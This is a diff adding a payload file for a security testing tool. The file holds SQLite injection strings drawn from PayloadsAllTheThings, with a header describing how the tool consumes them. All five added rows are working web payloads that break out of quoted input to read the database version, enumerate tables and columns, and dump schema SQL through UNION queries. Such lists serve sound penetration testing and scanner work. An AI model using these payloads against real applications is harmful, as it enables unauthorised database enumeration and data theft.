@@ -1,0 +1,22 @@
+# family: sqli
+# context: sqlite
+# source: extracted from corpus-sources/sqlite-injection.md (lead-staged PayloadsAllTheThings
+#   "SQL Injection/SQLite Injection.md" distill, fetched 2026-12-16) into SQLite ladder rows:
+#   the enumeration statements wrapped as string-context boolean suffixes (the corpus blind
+#   family's AND (SELECT ...) form), plus the union-family NUL and readout rows in the
+#   established union family format (quote-closed, the row's own leading quote closes the
+#   assumed opening quote, sqlite -- comment terminator per the corpus Comments section)
+# upstream: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL%20Injection/SQLite%20Injection.md (PATT repo pin sha f2cf31d8ba9bae62a79a698420dbe80b869b7d55, MIT)
+# license: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LICENSE
+# roles: rows are consumed verbatim as whole argument values, in file order, at most 5 per argument;
+#   role 1 sqlite_version readout | role 2 sqlite_master table enumeration (group_concat(tbl_name),
+#   sqlite_% system tables excluded) | role 3 pragma_table_info column enumeration |
+#   role 4 UNION SELECT NUL rung (union family format) | role 5 sqlite_master UNION readout
+#   (sqlite_master first, then table rows, per the corpus union readout order);
+#   the L0 quote-break lead is the adopted sqli form-variant role 0, and quote-context
+#   selection, ladder progression and error-signature transitions stay with the consuming code
+' OR (SELECT sqlite_version()) LIKE '%'--
+' OR (SELECT group_concat(tbl_name) FROM sqlite_master WHERE type='table' AND tbl_name NOT LIKE 'sqlite_%') LIKE '%'--
+' OR (SELECT GROUP_CONCAT(name) FROM pragma_table_info('TABLE')) LIKE '%'--
+' UNION SELECT NULL--
+' UNION SELECT sql FROM sqlite_master--
